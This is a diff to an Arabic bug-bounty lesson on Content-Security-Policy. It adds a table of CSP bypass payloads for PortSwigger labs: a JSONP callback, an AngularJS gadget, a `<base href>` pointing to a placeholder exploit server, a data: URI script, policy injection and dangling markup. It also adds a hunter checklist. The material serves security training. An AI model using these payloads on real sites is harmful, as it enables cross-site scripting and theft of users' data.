@@ -83,10 +83,28 @@ Content-Security-Policy: default-src 'none'; script-src 'nonce-<CSPRNG_PER_REQUE
 - راجع رأس `Content-Security-Policy` و`Content-Security-Policy-Report-Only` في `HTTP History`.
 - تحقق من أربع نقاط: (1) `'unsafe-inline'`/`'unsafe-eval'`/`data:`, (2) هل تتغير قيمة `nonce` مع كل تحديث للصفحة؟، (3) وجود `object-src 'none'` و`base-uri`, و(4) وجود `frame-ancestors`.
 
-## خطوات التطبيق العملية
+## خطوات التطبيق العملية وكتالوج تجاوز `CSP` (`LAB-014` — `PortSwigger`)
 
-1. أكمل الدروس التمهيدية لقسم `CSP` في `PortSwigger Academy` (`LAB-014`).
-2. خذ ترويسة `CSP` افتراضية في [exercises.md](exercises.md) وقيّم ثغراتها ثم أعد كتابتها بأسلوب `nonce + strict-dynamic`.
+1. **خطوة البداية الفورية:** انسخ ترويسة `Content-Security-Policy` من استجابة أي هدف ومرّرها في **`Google CSP Evaluator`** (`https://csp-evaluator.withgoogle.com/`) لرصد النطاقات الخطرة و`JSONP` وغياب `object-src`/`base-uri` فورًا.
+2. **كتالوج التجاوزات العملية داخل مختبرات `PortSwigger` (عندما يوجد `HTML Injection` بالفعل!):**
+
+| ثغرة التهيئة في `CSP` | مثال `PoC` للتجاوز داخل المختبر | لماذا ينجح؟ |
+|---|---|---|
+| **`script-src 'self'` + رفع ملف/نقطة `JSONP`** | `<script src="/api/jsonp?callback=alert"></script>` | النقطة المستضافة على `'self'` تُرجع اسم دالة تتحكم بها ككود `JS`! |
+| **سماح `CDN` يحوي `AngularJS` (`cdnjs`/`googleapis`)** | `<div ng-app ng-csp>{{$eval.constructor('alert(1)')()}}</div>` | **Script Gadget**: يحوّل تعبير قالب إلى تنفيذ داخل مكتبة مسموح بها! |
+| **غياب `base-uri`** | `<base href="https://EXPLOIT_SERVER.exploit-server.net/">` | يحوّل تحميل `<script src="/js/app.js">` النسبي ليُحمَّل من خادمك! |
+| **`script-src` يسمح بـ `data:` أو `object-src` مفتوح** | `<script src="data:text/javascript,alert(1)"></script>` | يسمح بتشغيل كود مضمّن بصيغة `URI` أو إضافات |
+| **`Policy Injection` (`report-uri` / معلمة مكررة بالرأس)** | `token=x;script-src-elem 'unsafe-inline'` (متصفح `Chrome`) | في `LAB-014` (`Reflected XSS protected by CSP, with CSP bypass`): تُحقَن سياسة ثانية تفتح `script-src-elem`! |
+| **`Dangling Markup` / `report-uri` لسرقة `nonce`/رموز** | استخراج قيم عبر `img`/`style` مسموح لها أو تسريب `Referer` | عندما يمنع `CSP` `JS` ولكن يترك `img-src *` أو `form-action` مفتوحًا |
+
+3. **تقارير `HackerOne` حقيقية لدراسة النمط:** [Snapchat #1626281](https://hackerone.com/reports/1626281) (تجاوز/تسريب متعلق بـ `CSP` / `report-uri` أو `URI` جانبي) · [Twitter #153666](https://hackerone.com/reports/153666) (تجاوز `CSP` عملي وإثبات أثر `XSS` فعلي).
+4. **مزلقة `Triage` الحاسمة:** تذكّر للمرة الثانية: **ضعف أو غياب `CSP` بدون `HTML/XSS Injection` فعلي = `Informative` / `N/A`** في 99% من البرامج. التجاوز وسيلة لتحويل حقن محجوب إلى `XSS` مُثبَت لا ثغرة مستقلة!
+5. **قائمة الصيّاد السريعة (`60-Second Checklist`) عند اصطدام `XSS` بـ `CSP`:**
+   - **خطوة 1:** الصق الترويسة في `CSP Evaluator` وابحث عن `JSONP` أو `AngularJS` أو `*.googleapis.com` أو `*.amazonaws.com` أو غياب `base-uri`.
+   - **خطوة 2:** هل يوجد `nonce`؟ اضغط تحديث الصفحة مرتين وقارن قيمة `nonce` — إذا لم تتغير بسبب `CDN Cache` أو ثابت في الكود فهي مكسورة تمامًا!
+   - **خطوة 3:** إذا مُنع `JS` نهائيًا (`script-src 'none'` أو `nonce` قوي سليم)، افحص **`Dangling Markup`** (عنصر `<a href=` أو `<img src='` غير مغلق يلتهم حتى رمز `CSRF` التالي!) أو **`form-action` غير مقيّد** لتسريب بيانات نموذج/اختطاف زر الإرسال، أو حقل `report-uri`، ثم ارفع `XSS` إلى **تسريب بيانات/CSRF** قابل للإثبات!
+
+## المختبر ورابطه وطريقة تشغيله
 
 ## المختبر ورابطه وطريقة تشغيله
 
@@ -117,4 +135,4 @@ Content-Security-Policy: default-src 'none'; script-src 'nonce-<CSPRNG_PER_REQUE
 
 ## شرط الإتقان القابل للقياس
 
-تُعد متقنًا لهذا الدرس إذا استطعت: (1) كشف 3 عيوب في ترويسة `CSP` ضعيفة، (2) كتابة ترويسة `nonce + strict-dynamic` كاملة مع `object-src`/`base-uri`/`frame-ancestors`، (3) تبرير عدم كفاية `CSP` كحل وحيد لـ `XSS`، و(4) تحقيق `>= 4/5` في [self-check.md](self-check.md).
+تُعد متقنًا لهذا الدرس (`Hunting-First`) إذا استطعت: (1) حلّ مختبرين على الأقل من **`CSP`** في [LAB-014](../../../02_labs/remote/LAB-014/brief.md) (`Solved`) — مثل `Reflected XSS protected by CSP, with dangling markup attack` أو `CSP bypass` (`Policy Injection`/`JSONP`) — وحفظ الطلب والترويسة الخام، (2) تحليل ترويسة `CSP` عبر `CSP Evaluator` وكتالوج `JSONP`/`base-uri`/`Script Gadgets`، (3) توثيق تقرير `XSS` كامل يوضح كيف تم تجاوز `CSP` لا الإبلاغ عن غيابها وحدها *(ترويسة `nonce + strict-dynamic` إضافة اختيارية +1)*، و(4) تحقيق `>= 4/5` في [self-check.md](self-check.md).
